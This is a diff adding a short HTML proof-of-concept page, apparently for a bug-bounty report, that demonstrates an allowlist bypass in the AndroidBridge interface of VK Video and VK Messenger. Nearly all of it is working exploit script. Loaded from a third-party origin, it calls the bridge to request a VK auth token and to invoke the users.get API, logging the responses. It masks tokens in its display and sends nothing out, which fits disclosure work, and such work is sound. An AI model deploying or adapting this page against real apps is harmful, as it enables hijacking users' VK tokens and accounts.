@@ -1,0 +1,26 @@
+<!doctype html>
+<html lang="ru">
+<head><meta charset="utf-8"><title>bb PoC — AndroidBridge allowlist bypass</title>
+<style>body{font:14px/1.4 monospace;background:#111;color:#ddd;padding:12px;word-break:break-all} pre{background:#1c1c1c;padding:8px;border-radius:6px;white-space:pre-wrap}</style>
+</head>
+<body>
+<h3>PoC: сторонний origin + AndroidBridge (VK Видео / VK Мессенджер)</h3>
+<div>origin: <b id="o"></b></div>
+<div>typeof AndroidBridge: <b id="t"></b></div>
+<button onclick="run()">Запросить токен (VKWebAppGetAuthToken)</button>
+<button onclick="api()">VK API users.get (VKWebAppCallAPIMethod)</button>
+<pre id="log"></pre>
+<script>
+var L = document.getElementById('log');
+function m(s){ s=String(s); return s.replace(/("access_token"\s*:\s*")[^"]{4}[^"]*/g,'$1<masked>').replace(/(access_token=)[^&\s#"']+/g,'$1<masked>'); }
+function w(s){ L.textContent += m(s) + "\n"; }
+document.getElementById('o').textContent = location.origin + location.pathname + location.search;
+document.getElementById('t').textContent = typeof AndroidBridge;
+window.addEventListener('VKWebAppEvent', function(e){ w('EVENT ' + JSON.stringify(e.detail || e)); });
+function q(name){ return (location.search.match(new RegExp('[?&]' + name + '=([^&]*)')) || [])[1]; }
+function appId(){ return parseInt(q('app_id') || '7297191', 10); }
+function run(){ try { AndroidBridge.VKWebAppGetAuthToken(JSON.stringify({app_id: appId(), scope: q('scope') || '', request_id: 'bb' + Date.now()})); w('sent VKWebAppGetAuthToken app_id=' + appId()); } catch(e){ w('ERR ' + e); } }
+function api(){ try { AndroidBridge.VKWebAppCallAPIMethod(JSON.stringify({method: 'users.get', params: {v: '5.199', fields: 'first_name,last_name,photo'}, request_id: 'ap' + Date.now()})); w('sent VKWebAppCallAPIMethod users.get'); } catch(e){ w('ERR ' + e); } }
+w('loaded ' + location.href);
+</script>
+</body></html>
